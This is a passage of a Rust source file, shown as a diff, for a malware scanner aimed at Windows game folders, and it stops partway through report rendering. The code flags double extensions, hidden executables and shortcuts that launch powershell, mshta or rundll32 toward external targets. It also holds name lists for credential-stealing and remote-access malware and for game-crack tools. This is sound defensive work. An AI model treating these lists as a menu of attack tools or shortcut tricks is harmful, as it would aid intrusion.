@@ -1,0 +1,908 @@
+//! Pipeline de scan dos jogos: inventario, heuristicas locais, veredito, DB e relatorios.
+use crate::core::proc;
+use crate::core::tasks::TaskCtx;
+use crate::core::virustotal::VTResult;
+use chrono::Local;
+use rusqlite::{params, Connection, OptionalExtension};
+use serde::{Deserialize, Serialize};
+use serde_json::{json, Value};
+use sha2::{Digest, Sha256};
+use std::collections::{HashMap, HashSet};
+use std::io::{Read, Seek, SeekFrom};
+use std::path::{Path, PathBuf};
+use walkdir::WalkDir;
+
+pub const PE_EXTS: &[&str] = &["exe", "dll", "scr", "pif", "com", "msi", "sys", "cpl", "ocx", "drv"];
+pub const SCRIPT_EXTS: &[&str] = &["bat", "cmd", "ps1", "vbs", "vbe", "js", "jse", "wsf", "wsh", "hta", "lnk", "url", "reg", "inf"];
+pub const RISK_VT_EXTS: &[&str] = &["exe", "dll", "scr", "pif", "com", "msi", "jar", "bat", "cmd", "ps1", "vbs", "vbe", "js", "jse", "wsf", "hta", "lnk"];
+pub const ARCHIVE_EXTS: &[&str] = &["zip", "rar", "7z", "iso", "img", "cab", "tar", "gz"];
+
+const RUNTIME_HINTS: &[&str] = &[
+    "unityplayer", "monobleedingedge", "_data\\managed", "_data\\plugins", "steam_api", "steamapps",
+    "redist", "vcredist", "directx", "dotnet", "physx", "oalinst", "bink2w64", "fmod", "crashhandler",
+    "easyanticheat", "eac_", "battleye", "beclient", "gog", "galaxy", "launcher", "createdump",
+];
+
+const CRACK_MARKERS: &[&str] = &[
+    "steam_api.dll", "steam_api64.dll", "steam_api_o.dll", "steamclient.dll", "steamclient64.dll",
+    "coldclientloader", "coldclient", "goldberg", "steamemu", "smartsteamemu", "greenluma", "cream_api",
+    "onlinefix", "online-fix", "codex", "rune", "tenoke", "razor1911", "reloaded", "prophet", "plaza",
+    "empress", "hoodlum", "elamigos", "machine4578", "0xdeadc0de", "steamless", "steamstub",
+];
+
+const SUSPICIOUS_NAME_MARKERS: &[&str] = &[
+    "mimikatz", "keylog", "stealer", "ransom", "njrat", "quasarrat", "cryptolocker", "lazagne",
+    "xworm", "remcos", "asyncrat", "darkcomet", "netwire", "hawkeye", "agenttesla",
+];
+
+pub fn ext_of(path: &Path) -> String {
+    path.extension().and_then(|s| s.to_str()).unwrap_or("").to_lowercase()
+}
+
+pub fn is_pe_ext(ext: &str) -> bool { PE_EXTS.contains(&ext.to_ascii_lowercase().as_str()) }
+pub fn is_script_ext(ext: &str) -> bool { SCRIPT_EXTS.contains(&ext.to_ascii_lowercase().as_str()) }
+pub fn is_vt_risk_ext(ext: &str) -> bool { RISK_VT_EXTS.contains(&ext.to_ascii_lowercase().as_str()) }
+
+/// Deteccao de PE: "MZ" + e_lfanew valido + assinatura "PE\0\0".
+pub fn is_pe_file(path: &Path) -> bool {
+    let Ok(mut f) = std::fs::File::open(path) else { return false; };
+    let mut dos = [0u8; 64];
+    if f.read_exact(&mut dos).is_err() { return false; }
+    if &dos[0..2] != b"MZ" { return false; }
+    let lfanew = u32::from_le_bytes([dos[0x3c], dos[0x3d], dos[0x3e], dos[0x3f]]) as u64;
+    if lfanew < 0x40 || lfanew > 1024 * 1024 { return false; }
+    if f.seek(SeekFrom::Start(lfanew)).is_err() { return false; }
+    let mut sig = [0u8; 4];
+    if f.read_exact(&mut sig).is_err() { return false; }
+    &sig == b"PE\0\0"
+}
+
+pub fn is_pe_bytes(bytes: &[u8]) -> bool {
+    if bytes.len() < 0x40 || &bytes[0..2] != b"MZ" { return false; }
+    let off = u32::from_le_bytes([bytes[0x3c], bytes[0x3d], bytes[0x3e], bytes[0x3f]]) as usize;
+    off + 4 <= bytes.len() && &bytes[off..off + 4] == b"PE\0\0"
+}
+
+/// Hash SHA-256 em streaming (arquivos grandes sem carregar tudo na RAM).
+pub fn sha256_file(path: &Path) -> Result<String, String> {
+    let mut f = std::fs::File::open(path).map_err(|e| format!("{}: {e}", path.display()))?;
+    let mut hasher = Sha256::new();
+    let mut buf = vec![0u8; 1024 * 1024];
+    loop {
+        let n = f.read(&mut buf).map_err(|e| e.to_string())?;
+        if n == 0 { break; }
+        hasher.update(&buf[..n]);
+    }
+    Ok(format!("{:x}", hasher.finalize()))
+}
+
+pub fn sha256_bytes(bytes: &[u8]) -> String {
+    let mut h = Sha256::new();
+    h.update(bytes);
+    format!("{:x}", h.finalize())
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Hash, Serialize, Deserialize)]
+#[serde(rename_all = "lowercase")]
+pub enum Severity {
+    Info,
+    Low,
+    Medium,
+    High,
+    Critical,
+}
+
+impl Severity {
+    pub fn label(&self) -> &'static str {
+        match self {
+            Severity::Info => "informativo",
+            Severity::Low => "baixo",
+            Severity::Medium => "médio",
+            Severity::High => "alto",
+            Severity::Critical => "crítico",
+        }
+    }
+    pub fn color(&self) -> eframe::egui::Color32 {
+        use eframe::egui::Color32;
+        match self {
+            Severity::Info => Color32::from_rgb(140, 160, 185),
+            Severity::Low => Color32::from_rgb(120, 180, 255),
+            Severity::Medium => Color32::from_rgb(245, 190, 80),
+            Severity::High => Color32::from_rgb(255, 120, 90),
+            Severity::Critical => Color32::from_rgb(255, 70, 70),
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct Finding {
+    pub category: String,
+    pub severity: Severity,
+    pub title: String,
+    pub detail: String,
+    #[serde(default)]
+    pub path: Option<String>,
+    #[serde(default)]
+    pub hash: Option<String>,
+    #[serde(default)]
+    pub rule: String,
+    #[serde(default)]
+    pub accepted: bool,
+}
+
+impl Finding {
+    pub fn new(category: &str, severity: Severity, rule: &str, title: &str, detail: impl Into<String>, path: Option<&Path>) -> Self {
+        Self {
+            category: category.to_string(),
+            severity,
+            title: title.to_string(),
+            detail: detail.into(),
+            path: path.map(|p| p.to_string_lossy().into_owned()),
+            hash: None,
+            rule: rule.to_string(),
+            accepted: false,
+        }
+    }
+    pub fn with_hash(mut self, hash: &str) -> Self {
+        if !hash.is_empty() { self.hash = Some(hash.to_string()); }
+        self
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct FileEntry {
+    pub path: PathBuf,
+    pub rel: String,
+    pub size: u64,
+    pub sha256: String,
+    pub is_pe: bool,
+    pub ext: String,
+    pub risk: bool,
+    pub hashed: bool,
+    #[serde(default)]
+    pub signature: Option<String>,
+}
+
+#[derive(Debug, Clone, Default, Serialize, Deserialize)]
+pub struct InventorySummary {
+    pub total_files: usize,
+    pub total_bytes: u64,
+    pub hashed_files: usize,
+    pub skipped_large: usize,
+    pub pe_files: usize,
+    pub risk_files: usize,
+    pub vt_queue_files: usize,
+    pub scripts: usize,
+    pub archives: usize,
+    pub signed_valid: usize,
+    pub signed_invalid: usize,
+    pub unsigned: usize,
+}
+
+#[derive(Debug, Clone)]
+pub struct ScanOptions {
+    /// 0 = sem limite; acima disso o arquivo entra no inventario sem hash.
+    pub hash_max_bytes: u64,
+    pub include_all_vt: bool,
+    pub skip_authenticode: bool,
+}
+
+impl Default for ScanOptions {
+    fn default() -> Self {
+        Self { hash_max_bytes: 0, include_all_vt: false, skip_authenticode: false }
+    }
+}
+
+fn rel_path(root: &Path, p: &Path) -> String {
+    p.strip_prefix(root).unwrap_or(p).to_string_lossy().replace('/', "\\")
+}
+
+pub fn collect_inventory(
+    root: &Path,
+    opts: &ScanOptions,
+    task: Option<&TaskCtx>,
+    progress: &mut dyn FnMut(usize, usize, &str),
+) -> Result<Vec<FileEntry>, String> {
+    if !root.is_dir() {
+        return Err(format!("pasta nao encontrada: {}", root.display()));
+    }
+    let files: Vec<PathBuf> = WalkDir::new(root).follow_links(false).into_iter().filter_map(Result::ok)
+        .filter(|e| e.file_type().is_file())
+        .map(|e| e.path().to_path_buf())
+        .collect();
+    let total = files.len();
+    let mut out = Vec::with_capacity(total);
+    for (i, p) in files.iter().enumerate() {
+        if task.map(|t| t.cancelled()).unwrap_or(false) {
+            return Err("cancelado".into());
+        }
+        let meta = match std::fs::metadata(p) { Ok(m) => m, Err(_) => continue };
+        let size = meta.len();
+        let ext = ext_of(p);
+        let pe = is_pe_file(p);
+        let risk = pe || is_vt_risk_ext(&ext);
+        let mut hashed = true;
+        let sha = if opts.hash_max_bytes > 0 && size > opts.hash_max_bytes {
+            hashed = false;
+            String::new()
+        } else {
+            sha256_file(p).unwrap_or_default()
+        };
+        if i % 25 == 0 || i + 1 == total {
+            progress(i + 1, total, &format!("Inventariando {}/{}", i + 1, total));
+        }
+        out.push(FileEntry { path: p.clone(), rel: rel_path(root, p), size, sha256: sha, is_pe: pe, ext, risk, hashed, signature: None });
+    }
+    Ok(out)
+}
+
+/// Consulta Authenticode em lote via PowerShell. Retorna mapa caminho -> status (Valid/NotSigned/...).
+pub fn authenticode_batch(paths: &[PathBuf]) -> HashMap<String, String> {
+    let mut out = HashMap::new();
+    for chunk in paths.chunks(25) {
+        let list: Vec<String> = chunk.iter().map(|p| p.to_string_lossy().into_owned()).collect();
+        let script = r#"
+$out = @()
+foreach ($p in @($paths)) {
+  try {
+    $s = Get-AuthenticodeSignature -LiteralPath $p -ErrorAction Stop
+    $out += [pscustomobject]@{ path = $p; status = [string]$s.Status; signer = if ($s.SignerCertificate) { [string]$s.SignerCertificate.Subject } else { '' } }
+  } catch {
+    $out += [pscustomobject]@{ path = $p; status = 'Erro'; signer = '' }
+  }
+}
+$out
+"#;
+        if let Ok(v) = proc::run_ps_json(script, Some(&json!({ "paths": list })), 120) {
+            let arr = match v { Value::Array(a) => a, Value::Null => vec![], other => vec![other] };
+            for item in arr {
+                if let (Some(p), Some(s)) = (item["path"].as_str(), item["status"].as_str()) {
+                    out.insert(p.to_string(), s.to_string());
+                }
+            }
+        }
+    }
+    out
+}
+
+pub fn is_crack_fp_path(rel_or_path: &str) -> bool {
+    let low = rel_or_path.to_lowercase().replace('/', "\\");
+    let fname = low.rsplit('\\').next().unwrap_or(&low);
+    if fname.starts_with("steam_api") && fname.ends_with(".dll") {
+        return true;
+    }
+    CRACK_MARKERS.iter().any(|m| low.contains(m))
+}
+
+pub fn is_runtime_path(rel: &str) -> bool {
+    let low = rel.to_lowercase().replace('/', "\\");
+    RUNTIME_HINTS.iter().any(|h| low.contains(h))
+}
+
+pub fn is_installer_name(name: &str) -> bool {
+    let n = name.to_lowercase();
+    ["setup", "redist", "vcredist", "dxsetup", "dxwebsetup", "physx", "oalinst", "unins", "install", "dotnet", "directx"]
+        .iter().any(|k| n.contains(k))
+}
+
+pub fn is_activator_name(name: &str) -> bool {
+    let n = name.to_lowercase();
+    ["crack", "trainer", "keygen", "ativador", "ativacao", "ativação", "ativar", "activate", "activation", "patch", "nosteam", "online-fix", "onlinefix", "goldberg", "cream_api", "steamemu", "smartsteamemu", "coldclient"]
+        .iter().any(|k| n.contains(k))
+}
+
+/// Dupla extensao: ex. "foto.jpg.exe" ou "doc.pdf.scr".
+pub fn has_double_extension(name: &str) -> bool {
+    let parts: Vec<&str> = name.split('.').collect();
+    if parts.len() < 3 { return false; }
+    let last = parts[parts.len() - 1].to_lowercase();
+    let prev = parts[parts.len() - 2].to_lowercase();
+    if prev.is_empty() || last.is_empty() { return false; }
+    let danger = PE_EXTS.contains(&last.as_str()) || SCRIPT_EXTS.contains(&last.as_str());
+    danger && prev.len() >= 2
+}
+
+/// Le strings de um .lnk (ASCII e UTF-16LE) e decide se e suspeito.
+pub fn lnk_suspicion(path: &Path) -> Option<(Severity, String)> {
+    let bytes = std::fs::read(path).ok()?;
+    let ascii: String = bytes.iter().map(|b| if (0x20..0x7f).contains(b) { *b as char } else { ' ' }).collect();
+    let mut utf16 = String::new();
+    let mut i = 0;
+    while i + 1 < bytes.len() {
+        let code = u16::from_le_bytes([bytes[i], bytes[i + 1]]);
+        if code >= 0x20 && code < 0x7f { utf16.push(code as u8 as char); } else { utf16.push(' '); }
+        i += 2;
+    }
+    let all = format!("{ascii}\n{utf16}").to_lowercase();
+    let mut hits = Vec::new();
+    for (key, label) in [
+        ("powershell", "PowerShell"), ("cmd.exe", "cmd.exe"), ("cmd /c", "cmd /c"), ("wscript", "wscript"),
+        ("cscript", "cscript"), ("mshta", "mshta"), ("rundll32", "rundll32"), ("regsvr32", "regsvr32"),
+        ("http://", "URL http"), ("https://", "URL https"), ("\\\\", "caminho UNC"),
+    ] {
+        if all.contains(key) { hits.push(label); }
+    }
+    if hits.is_empty() { return None; }
+    let has_shell = hits.iter().any(|h| ["PowerShell", "cmd.exe", "cmd /c", "wscript", "cscript", "mshta", "rundll32", "regsvr32"].contains(h));
+    let has_target = hits.iter().any(|h| h.starts_with("URL") || *h == "caminho UNC");
+    if has_shell && has_target {
+        Some((Severity::High, format!("Atalho executa interpretador com alvo externo: {}", hits.join(", "))))
+    } else if has_shell {
+        Some((Severity::High, format!("Atalho aponta para interpretador de comandos: {}", hits.join(", "))))
+    } else {
+        Some((Severity::Medium, format!("Atalho aponta para destino externo: {}", hits.join(", "))))
+    }
+}
+
+/// Bytes iniciais para analise de strings (limite de 8 MB).
+pub fn read_head(path: &Path, max: usize) -> Vec<u8> {
+    let Ok(f) = std::fs::File::open(path) else { return Vec::new(); };
+    let mut buf = Vec::new();
+    let _ = f.take(max as u64).read_to_end(&mut buf);
+    buf
+}
+
+pub fn heuristic_findings(entries: &[FileEntry]) -> Vec<Finding> {
+    let mut findings = Vec::new();
+    for e in entries {
+        let name = e.path.file_name().and_then(|s| s.to_str()).unwrap_or("").to_string();
+        let lname = name.to_lowercase();
+        // 1. dupla extensao
+        if has_double_extension(&name) {
+            findings.push(Finding::new("heuristica", Severity::High, "double_ext", "Dupla extensão suspeita",
+                format!("O arquivo '{name}' usa extensão dupla para se disfarçar de documento/mídia."), Some(&e.path)).with_hash(&e.sha256));
+        }
+        // 2. PE com extensao nao-PE
+        if e.is_pe && !is_pe_ext(&e.ext) {
+            findings.push(Finding::new("heuristica", Severity::High, "pe_hidden_ext", "Executável PE com extensão não-executável",
+                format!("'{name}' tem cabeçalho PE (executável Windows) mas extensão '.{}'.", e.ext), Some(&e.path)).with_hash(&e.sha256));
+        }
+        // 3. .lnk suspeito
+        if e.ext == "lnk" {
+            if let Some((sev, detail)) = lnk_suspicion(&e.path) {
+                findings.push(Finding::new("heuristica", sev, "lnk_suspicious", "Atalho .lnk suspeito", detail, Some(&e.path)).with_hash(&e.sha256));
+            }
+        }
+        // 4. executavel nao assinado fora de runtime conhecido
+        if let Some(sig) = &e.signature {
+            if e.is_pe && (sig == "NotSigned" || sig == "HashMismatch" || sig == "NotTrusted" || sig == "UnknownError") {
+                if is_installer_name(&name) {
+                    findings.push(Finding::new("assinatura", Severity::Low, "installer_unsigned", "Instalador/redistribuível sem assinatura válida",
+                        format!("'{name}' tem assinatura Authenticode '{sig}'; redistribuíveis legítimos costumam ser assinados."), Some(&e.path)).with_hash(&e.sha256));
+                } else if is_activator_name(&name) || is_activator_name(&e.rel) || is_crack_fp_path(&e.rel) {
+                    findings.push(Finding::new("assinatura", Severity::Info, "crack_unsigned", "Artefato de crack/ativação sem assinatura",
+                        format!("'{name}' parece ser crack/ativador/emu (assinatura '{sig}') — típico de jogos piratas, informativo."), Some(&e.path)).with_hash(&e.sha256));
+                } else if !is_runtime_path(&e.rel) {
+                    findings.push(Finding::new("assinatura", Severity::Info, "unsigned_exe", "Executável sem assinatura válida",
+                        format!("'{name}' tem assinatura '{sig}' e está fora de pasta de runtime conhecida."), Some(&e.path)).with_hash(&e.sha256));
+                }
+            }
+        }
+        // 5. nomes de ferramentas maliciosas conhecidas
+        for marker in SUSPICIOUS_NAME_MARKERS {
+            if lname.contains(marker) || e.rel.to_lowercase().contains(marker) {
+                findings.push(Finding::new("heuristica", Severity::High, "suspicious_name", "Nome de ferramenta maliciosa conhecida",
+                    format!("O caminho '{}' contém o marcador '{}'.", e.rel, marker), Some(&e.path)).with_hash(&e.sha256));
+                break;
+            }
+        }
+        // 6. artefato de crack/trainer (informativo)
+        if is_activator_name(&name) || is_activator_name(&e.rel) {
+            // evita duplicar com o achado de assinatura
+            if !findings.iter().any(|f| f.rule == "crack_unsigned" && f.path.as_deref() == Some(e.path.to_string_lossy().as_ref())) {
+                findings.push(Finding::new("crack", Severity::Info, "crack_artifact", "Artefato de crack/ativação/trainer",
+                    format!("'{}' tem nome típico de ativador/crack/trainer; verifique comportamento e dependências antes de confiar.", e.rel),
+                    Some(&e.path)).with_hash(&e.sha256));
+            }
+        }
+    }
+    findings
+}
+
+/// Converte resultado do VT em achados locais (respeitando FP de crack).
+pub fn vt_findings(entries: &[FileEntry], vt_results: &[VTResult]) -> Vec<Finding> {
+    let by_hash: HashMap<&str, &FileEntry> = entries.iter().filter(|e| !e.sha256.is_empty()).map(|e| (e.sha256.as_str(), e)).collect();
+    let mut out = Vec::new();
+    for r in vt_results {
+        if r.status == "enviado" || r.status == "nao_encontrado" { continue; }
+        let Some(e) = by_hash.get(r.id.as_str()) else { continue; };
+        let crack = is_crack_fp_path(&e.rel);
+        if r.malicious > 0 || r.suspicious > 0 {
+            let sev = if r.malicious > 0 {
+                if crack && r.malicious <= 3 { Severity::Info } else { Severity::High }
+            } else if crack && r.suspicious <= 3 { Severity::Info } else { Severity::Medium };
+            let title = if crack && r.malicious > 0 && r.malicious <= 3 {
+                "Provável falso positivo de crack (informativo)"
+            } else if r.malicious > 0 {
+                "VirusTotal: detectado como malicioso"
+            } else {
+                "VirusTotal: sinalizado como suspeito"
+            };
+            out.push(Finding::new("virustotal", sev, "vt_detection", title,
+                format!("{}: {} malicioso(s), {} suspeito(s) de {} engines. Link: https://www.virustotal.com/gui/file/{}",
+                    e.rel, r.malicious, r.suspicious, r.engines, e.sha256),
+                Some(&e.path)).with_hash(&e.sha256));
+        }
+    }
+    out
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
+pub enum Verdict { Limpo, Suspeito, Ameaca, Inconclusivo }
+
+impl Verdict {
+    pub fn label(&self) -> &'static str {
+        match self {
+            Verdict::Limpo => "Limpo",
+            Verdict::Suspeito => "Suspeito",
+            Verdict::Ameaca => "Ameaça",
+            Verdict::Inconclusivo => "Inconclusivo",
+        }
+    }
+    pub fn color(&self) -> eframe::egui::Color32 {
+        use eframe::egui::Color32;
+        match self {
+            Verdict::Limpo => Color32::from_rgb(80, 200, 120),
+            Verdict::Suspeito => Color32::from_rgb(245, 190, 80),
+            Verdict::Ameaca => Color32::from_rgb(255, 90, 90),
+            Verdict::Inconclusivo => Color32::from_rgb(150, 165, 185),
+        }
+    }
+}
+
+/// Veredito a partir dos achados (ja filtrados por aceites) e cobertura dos scanners.
+pub fn compute_verdict(
+    findings: &[Finding],
+    defender_ran: bool,
+    defender_detected: bool,
+    vt_key_present: bool,
+    vt_checked: usize,
+    vt_queue: usize,
+    vt_malicious_files: usize,
+    vt_suspicious_files: usize,
+    vt_pending_quota: usize,
+) -> (Verdict, String) {
+    if defender_detected || vt_malicious_files > 0 {
+        return (Verdict::Ameaca, format!("Defender detectou ameaça: {defender_detected}; arquivos maliciosos no VirusTotal: {vt_malicious_files}"));
+    }
+    let has_high = findings.iter().any(|f| f.severity >= Severity::High);
+    let has_medium = findings.iter().any(|f| f.severity >= Severity::Medium);
+    if has_high {
+        let n = findings.iter().filter(|f| f.severity >= Severity::High).count();
+        return (Verdict::Suspeito, format!("{n} achado(s) de severidade alta (ativação/evasão/downloader/dependência)"));
+    }
+    if has_medium || vt_suspicious_files > 0 {
+        return (Verdict::Suspeito, format!("achados médios ou suspeita no VirusTotal (arquivos suspeitos: {vt_suspicious_files})"));
+    }
+    let coverage_ok = defender_ran || (vt_key_present && vt_queue > 0 && vt_checked >= vt_queue && vt_pending_quota == 0);
+    if coverage_ok {
+        let mut reason = String::from("Nenhuma ameaça encontrada");
+        if !defender_ran { reason.push_str(" (heurísticas + VirusTotal; Defender não executado)"); }
+        (Verdict::Limpo, reason)
+    } else if vt_key_present && vt_pending_quota > 0 {
+        (Verdict::Inconclusivo, format!("Scan parcial: {} arquivo(s) pendentes por cota no VirusTotal", vt_pending_quota))
+    } else {
+        (Verdict::Inconclusivo, "Sem cobertura suficiente: configure a chave do VirusTotal e/ou rode o scan do Defender".into())
+    }
+}
+
+/// Filtra achados aceitos (por hash ou caminho) e marca `accepted`.
+pub fn apply_accepted(findings: &[Finding], accepted_keys: &HashSet<String>) -> Vec<Finding> {
+    findings.iter().map(|f| {
+        let mut f2 = f.clone();
+        let by_hash = f.hash.as_ref().map(|h| accepted_keys.contains(&h.to_lowercase())).unwrap_or(false);
+        let by_path = f.path.as_ref().map(|p| {
+            let low = p.to_lowercase();
+            accepted_keys.contains(&low) || accepted_keys.contains(&format!("rule:{}:{}", f.rule, low))
+        }).unwrap_or(false);
+        f2.accepted = by_hash || by_path;
+        f2
+    }).collect()
+}
+
+pub fn effective_findings(findings: &[Finding]) -> Vec<Finding> {
+    findings.iter().filter(|f| !f.accepted).cloned().collect()
+}
+
+// ------------------------- Banco de estado (scans.db) -------------------------
+
+pub fn open_db(db_path: &Path) -> Result<Connection, String> {
+    if let Some(parent) = db_path.parent() {
+        let _ = std::fs::create_dir_all(parent);
+    }
+    let conn = Connection::open(db_path).map_err(|e| format!("sqlite: {e}"))?;
+    conn.execute_batch(
+        "CREATE TABLE IF NOT EXISTS scans (
+            id TEXT PRIMARY KEY,
+            target_name TEXT,
+            target_path TEXT,
+            kind TEXT,
+            started_at TEXT,
+            finished_at TEXT,
+            verdict TEXT,
+            summary TEXT,
+            report_json TEXT
+        );
+        CREATE TABLE IF NOT EXISTS accepted_fps (
+            key TEXT PRIMARY KEY,
+            note TEXT,
+            created_at TEXT
+        );",
+    ).map_err(|e| format!("sqlite schema: {e}"))?;
+    Ok(conn)
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct ScanSummaryRow {
+    pub id: String,
+    pub target_name: String,
+    pub target_path: String,
+    pub kind: String,
+    pub started_at: String,
+    pub finished_at: String,
+    pub verdict: String,
+    pub summary: String,
+}
+
+pub fn save_scan_row(db_path: &Path, row: &ScanSummaryRow, report_json: &str) -> Result<(), String> {
+    let conn = open_db(db_path)?;
+    conn.execute(
+        "INSERT INTO scans (id, target_name, target_path, kind, started_at, finished_at, verdict, summary, report_json)
+         VALUES (?1,?2,?3,?4,?5,?6,?7,?8,?9)
+         ON CONFLICT(id) DO UPDATE SET target_name=?2, target_path=?3, kind=?4, started_at=?5, finished_at=?6, verdict=?7, summary=?8, report_json=?9",
+        params![row.id, row.target_name, row.target_path, row.kind, row.started_at, row.finished_at, row.verdict, row.summary, report_json],
+    ).map_err(|e| e.to_string())?;
+    Ok(())
+}
+
+pub fn list_scans(db_path: &Path, limit: usize) -> Vec<ScanSummaryRow> {
+    let Ok(conn) = open_db(db_path) else { return Vec::new(); };
+    let mut stmt = match conn.prepare("SELECT id, target_name, target_path, kind, started_at, finished_at, verdict, summary FROM scans ORDER BY started_at DESC LIMIT ?1") {
+        Ok(s) => s, Err(_) => return Vec::new(),
+    };
+    let rows = stmt.query_map(params![limit as i64], |r| Ok(ScanSummaryRow {
+        id: r.get(0)?, target_name: r.get(1)?, target_path: r.get(2)?, kind: r.get(3)?,
+        started_at: r.get(4)?, finished_at: r.get(5)?, verdict: r.get(6)?, summary: r.get(7)?,
+    })).ok();
+    rows.map(|it| it.filter_map(Result::ok).collect()).unwrap_or_default()
+}
+
+pub fn latest_scan_for(db_path: &Path, target_path: &str) -> Option<ScanSummaryRow> {
+    let conn = open_db(db_path).ok()?;
+    conn.query_row(
+        "SELECT id, target_name, target_path, kind, started_at, finished_at, verdict, summary FROM scans WHERE lower(target_path) = lower(?1) ORDER BY started_at DESC LIMIT 1",
+        params![target_path],
+        |r| Ok(ScanSummaryRow {
+            id: r.get(0)?, target_name: r.get(1)?, target_path: r.get(2)?, kind: r.get(3)?,
+            started_at: r.get(4)?, finished_at: r.get(5)?, verdict: r.get(6)?, summary: r.get(7)?,
+        }),
+    ).optional().ok().flatten()
+}
+
+pub fn get_scan_report(db_path: &Path, id: &str) -> Option<String> {
+    let conn = open_db(db_path).ok()?;
+    conn.query_row("SELECT report_json FROM scans WHERE id = ?1", params![id], |r| r.get::<_, String>(0)).optional().ok().flatten()
+}
+
+pub fn accept_fp(db_path: &Path, key: &str, note: &str) -> Result<(), String> {
+    let conn = open_db(db_path)?;
+    conn.execute(
+        "INSERT INTO accepted_fps (key, note, created_at) VALUES (?1,?2,?3) ON CONFLICT(key) DO UPDATE SET note=?2, created_at=?3",
+        params![key.to_lowercase(), note, Local::now().to_rfc3339()],
+    ).map_err(|e| e.to_string())?;
+    Ok(())
+}
+
+pub fn remove_accepted_fp(db_path: &Path, key: &str) -> Result<(), String> {
+    let conn = open_db(db_path)?;
+    conn.execute("DELETE FROM accepted_fps WHERE key = ?1", params![key.to_lowercase()]).map_err(|e| e.to_string())?;
+    Ok(())
+}
+
+pub fn list_accepted_fps(db_path: &Path) -> Vec<(String, String, String)> {
+    let Ok(conn) = open_db(db_path) else { return Vec::new(); };
+    let mut stmt = match conn.prepare("SELECT key, note, created_at FROM accepted_fps ORDER BY created_at DESC") { Ok(s) => s, Err(_) => return Vec::new() };
+    let rows = stmt.query_map([], |r| Ok((r.get::<_, String>(0)?, r.get::<_, String>(1)?, r.get::<_, String>(2)?))).ok();
+    rows.map(|it| it.filter_map(Result::ok).collect()).unwrap_or_default()
+}
+
+// ------------------------- Relatorio -------------------------
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct DefenderSummary {
+    pub ran: bool,
+    pub detect_only: bool,
+    pub exit_code: i32,
+    pub detections: Vec<String>,
+    pub canceled: bool,
+    pub notes: Vec<String>,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct ScanReport {
+    pub id: String,
+    pub target_name: String,
+    pub target_path: String,
+    pub kind: String,
+    pub started_at: String,
+    pub finished_at: String,
+    pub duration_ms: u128,
+    pub verdict: Verdict,
+    pub verdict_reason: String,
+    pub inventory: InventorySummary,
+    pub findings: Vec<Finding>,
+    pub vt_results: Vec<VTResult>,
+    pub vt_pending_quota: usize,
+    pub vt_errors: Vec<String>,
+    pub vt_key_present: bool,
+    #[serde(default)]
+    pub defender: Option<DefenderSummary>,
+    #[serde(default)]
+    pub dependencies: Option<crate::core::game_deps::DependencyReport>,
+    #[serde(default)]
+    pub network: Option<crate::core::game_deps::NetworkReport>,
+    #[serde(default)]
+    pub notes: Vec<String>,
+}
+
+pub fn new_scan_id(target_name: &str) -> String {
+    let stamp = Local::now().format("%Y%m%d-%H%M%S").to_string();
+    let slug: String = target_name.chars().map(|c| if c.is_ascii_alphanumeric() { c.to_ascii_lowercase() } else { '-' }).collect();
+    let slug: String = slug.split('-').filter(|s| !s.is_empty()).collect::<Vec<_>>().join("-");
+    let suffix: String = if slug.is_empty() { "alvo".to_string() } else { slug.chars().take(28).collect() };
+    format!("scan-{stamp}-{suffix}")
+}
+
+pub fn fmt_bytes(n: u64) -> String {
+    if n >= 1024 * 1024 * 1024 { format!("{:.2} GB", n as f64 / (1024.0 * 1024.0 * 1024.0)) }
+    else if n >= 1024 * 1024 { format!("{:.1} MB", n as f64 / (1024.0 * 1024.0)) }
+    else if n >= 1024 { format!("{:.1} KB", n as f64 / 1024.0) }
+    else { format!("{n} B") }
+}
+
+pub fn render_markdown(r: &ScanReport) -> String {
+    let mut m = String::new();
+    m.push_str(&format!("# PC Sentinel — Relatório de scan\n\n"));
+    m.push_str(&format!("- **Alvo:** {} (`{}`)\n- **Tipo:** {}\n- **Início:** {}\n- **Fim:** {}\n- **Duração:** {:.1} s\n",
+        r.target_name, r.target_path, r.kind, r.started_at, r.finished_at, r.duration_ms as f64 / 1000.0));
+    m.push_str(&format!("- **Veredito:** **{}** — {}\n\n", r.verdict.label(), r.verdict_reason));
+    m.push_str("## Inventário\n\n");
+    m.push_str(&format!("- Arquivos: {} ({} )\n- Com hash: {} | pulados por tamanho: {}\n- PEs: {} | scripts: {} | arquivos de risco/VT: {} | fila VT: {}\n- Assinaturas: {} válidas, {} inválidas, {} sem assinatura\n\n",
+        r.inventory.total_files, fmt_bytes(r.inventory.total_bytes), r.inventory.hashed_files, r.inventory.skipped_large,
+        r.inventory.pe_files, r.inventory.scripts, r.inventory.risk_files, r.inventory.vt_queue_files,
+        r.inventory.signed_valid, r.inventory.signed_invalid, r.inventory.unsigned));
+    m.push_str(&format!("## Achados ({})\n\n", r.findings.len()));
+    if r.findings.is_empty() { m.push_str("Nenhum achado heurístico.\n\n"); }
+    for f in &r.findings {
+        let acc = if f.accepted { " _(aceito como FP)_" } else { "" };
+        m.push_str(&format!("- **[{}] {}**{} — {}\n  - {}\n", f.severity.label(), f.title, acc, f.detail, f.path.clone().unwrap_or_default()));
+    }
+    m.push_str("\n## VirusTotal\n\n");
+    if !r.vt_key_present {
+        m.push_str("Chave do VirusTotal não configurada — etapa ignorada.\n\n");
+    } else {
+        m.push_str(&format!("Consultados: {} | pendentes por cota: {} | erros: {}\n\n", r.vt_results.len(), r.vt_pending_quota, r.vt_errors.len()));
+        for v in &r.vt_results {
+            m.push_str(&format!("- `{}` — **{}**: {} malicioso(s), {} suspeito(s), {} de {} engines{}\n", &v.id[..v.id.len().min(16)], v.status, v.malicious, v.suspicious, v.undetected, v.engines, if v.from_cache { " (cache)" } else { "" }));
+        }
+        for e in &r.vt_errors { m.push_str(&format!("- Erro: {e}\n")); }
+        m.push('\n');
+    }
+    if let Some(d) = &r.defender {
+        m.push_str("## Microsoft Defender\n\n");
+        m.push_str(&format!("- Executado: {} | só detectar: {} | código de saída: {} | cancelado: {}\n", d.ran, d.detect_only, d.exit_code, d.canceled));
